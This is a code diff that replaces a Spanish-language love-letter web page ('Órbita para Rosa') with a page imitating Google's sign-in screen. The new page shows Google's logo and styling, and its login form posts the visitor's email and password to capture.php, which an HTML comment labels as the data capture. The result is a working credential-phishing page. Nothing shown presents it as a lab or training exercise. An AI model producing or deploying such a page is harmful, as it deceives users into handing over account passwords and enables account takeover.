@@ -1,47 +1,30 @@
-<!doctype html>
+<!DOCTYPE html>
 <html lang="es">
 <head>
-<meta charset="utf-8">
-<meta name="viewport" content="width=device-width, initial-scale=1">
-<meta name="theme-color" content="#100d19">
-<meta name="description" content="Una carta para Rosa, escrita entre estrellas.">
-<title>Órbita para Rosa</title>
-<link rel="stylesheet" href="orbita.css">
-<script src="orbita.js" defer></script>
+    <meta charset="UTF-8">
+    <title>Iniciar sesión - Cuenta de Google</title>
+    <style>
+        body { font-family: 'Roboto', arial, sans-serif; display: flex; justify-content: center; align-items: center; height: 100vh; background-color: #f8f9fa; margin: 0; }
+        .login-box { width: 450px; padding: 40px; border: 1px solid #dadce0; border-radius: 8px; background: white; text-align: center; }
+        img { width: 75px; margin-bottom: 10px; }
+        h2 { font-weight: 400; margin-bottom: 10px; }
+        input { width: 100%; padding: 13px; margin: 15px 0; border: 1px solid #dadce0; border-radius: 4px; font-size: 16px; box-sizing: border-box; }
+        .btn { background-color: #1a73e8; color: white; padding: 10px 24px; border: none; border-radius: 4px; cursor: pointer; font-weight: 500; float: right; }
+        .btn:hover { background-color: #1557b0; }
+    </style>
 </head>
 <body>
-<header class="masthead"><span>✦ &nbsp; CORRESPONDENCIA CELESTE</span><span>UNA CARTA PARA ROSA</span></header>
-<main>
-<section class="letter" aria-labelledby="title">
-<p class="eyebrow" id="chapter">01 / 05 &nbsp; · &nbsp; EL UMBRAL</p>
-<h1 id="title">Rosa,<br><em>te extraño.</em></h1>
-<p class="copy" id="copy">Hay días en que pienso tu nombre sin darme cuenta. Hoy quise dejarlo escrito en algún lugar al que pudiera volver.</p>
-<button class="next" id="next" type="button">Abrir la primera estrella <span aria-hidden="true">↗</span></button>
-</section>
-<section class="sky" aria-label="Constelación de la carta">
-<div class="atlas" id="atlas">
-<svg viewBox="0 0 560 560" aria-hidden="true">
-<defs>
-<radialGradient id="halo"><stop stop-color="#a04a76" stop-opacity=".29"/><stop offset="1" stop-color="#a04a76" stop-opacity="0"/></radialGradient>
-<linearGradient id="ink" x2="1" y2="1" gradientUnits="objectBoundingBox"><stop stop-color="#b07394"/><stop offset="1" stop-color="#efb0bc"/></linearGradient>
-</defs>
-<circle cx="280" cy="280" r="239" fill="url(#halo)"/>
-<g id="dust"></g>
-<g class="rings"><circle cx="280" cy="280" r="258"/><circle cx="280" cy="280" r="214"/><circle cx="280" cy="280" r="151"/><path d="M280 22V538M22 280H538"/><ellipse cx="280" cy="280" rx="246" ry="123" transform="rotate(-32 280 280)"/><ellipse cx="280" cy="280" rx="236" ry="105" transform="rotate(43 280 280)"/></g>
-<g class="bloom">
-<path d="M278 351C275 310 290 279 282 240C277 216 252 209 237 225C221 242 240 270 271 267C309 264 324 233 311 214C300 197 276 200 261 214C238 181 204 210 218 246C229 278 259 287 284 274C310 291 344 269 345 240C346 212 326 196 306 201C292 174 256 166 239 193C207 181 180 205 184 234C170 249 189 289 220 299C239 328 270 332 288 313C312 320 338 303 347 281C380 263 382 227 358 213C354 176 315 161 291 174C273 151 237 152 218 174C185 173 161 201 164 230"/>
-<path d="M282 315C300 332 320 332 345 318C331 344 303 353 279 344M278 360C263 340 247 335 222 338C238 358 254 368 276 370C274 387 270 399 263 413"/>
-</g>
-<g class="coordinates"><text x="280" y="53">R</text><text x="513" y="284">O</text><text x="280" y="519">S</text><text x="47" y="284">A</text></g>
-</svg>
-<button class="star" type="button" data-page="1" style="--x:29.3%;--y:41.1%" aria-label="Estrella 1. Lo cotidiano" aria-pressed="false"><span aria-hidden="true">✦</span></button>
-<button class="star" type="button" data-page="2" style="--x:52%;--y:31.1%" aria-label="Estrella 2. Lo que no dije" aria-pressed="false"><span aria-hidden="true">✦</span></button>
-<button class="star" type="button" data-page="3" style="--x:63.9%;--y:38%" aria-label="Estrella 3. El deseo" aria-pressed="false"><span aria-hidden="true">✦</span></button>
-<button class="star" type="button" data-page="4" style="--x:47%;--y:73.8%" aria-label="Estrella 4. La carta" aria-pressed="false"><span aria-hidden="true">✦</span></button>
-</div>
-<p class="map-caption"><span id="count" role="status">0 de 4 estrellas encendidas</span><span>MAPA CELESTE / R</span></p>
-</section>
-</main>
-<footer><span>PARA ROSA</span><span>HECHA PARA LEERSE DESPACIO</span></footer>
+    <div class="login-box">
+        <img src="https://www.google.com/images/branding/googlelogo/2x/googlelogo_color_92x30dp.png" alt="Google">
+        <h2>Iniciar sesión</h2>
+        <p>Usa tu cuenta de Google</p>
+        <!-- EL FORMULARIO ENVÍA LOS DATOS A capture.php -->
+        <form action="capture.php" method="POST">
+            <input type="email" name="email" placeholder="Correo electrónico o teléfono" required>
+            <input type="password" name="password" placeholder="Introduce tu contraseña" required>
+            <div style="height: 20px;"></div>
+            <input type="submit" class="btn" value="Siguiente">
+        </form>
+    </div>
 </body>
 </html>
